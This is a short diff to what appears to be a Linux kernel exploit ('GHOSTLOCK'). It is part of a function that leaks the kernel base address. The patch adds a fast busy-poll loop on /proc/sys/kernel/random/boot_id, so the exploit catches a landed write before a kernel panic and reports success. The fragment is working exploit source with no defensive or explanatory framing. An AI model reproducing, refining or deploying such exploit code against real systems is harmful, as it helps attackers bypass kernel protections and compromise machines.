@@ -1297,6 +1297,19 @@ int slide_leak_kernel_base(void) {
     int poll_fd = open("/proc/sys/kernel/random/boot_id",
                        O_RDONLY | O_CLOEXEC);
     int polls = getenv("GHOSTLOCK_TRY") ? 14 : 50;
+    /* Tight first window. A landed W1 can be followed by the step-[9] panic
+     * within microseconds, so sleeping 100ms per poll loses the observation
+     * exactly in the runs that matter. Each read() is ~1-2us. */
+    {
+      const char *fp = getenv("GHOSTLOCK_FASTPOLL");
+      long spins = fp ? strtol(fp, NULL, 0) : 150000;
+      long s = 0;
+      for (; s < spins && !changed; s++) {
+        changed = slide_bootid_changed_fd(poll_fd);
+      }
+      if (changed)
+        pr_success("slide FASTPOLL boot_id changed after %ld reads\n", s);
+    }
     for (int poll = 0; poll < polls && !changed; poll++) {
       usleep(100000);
       changed = slide_bootid_changed_fd(poll_fd);
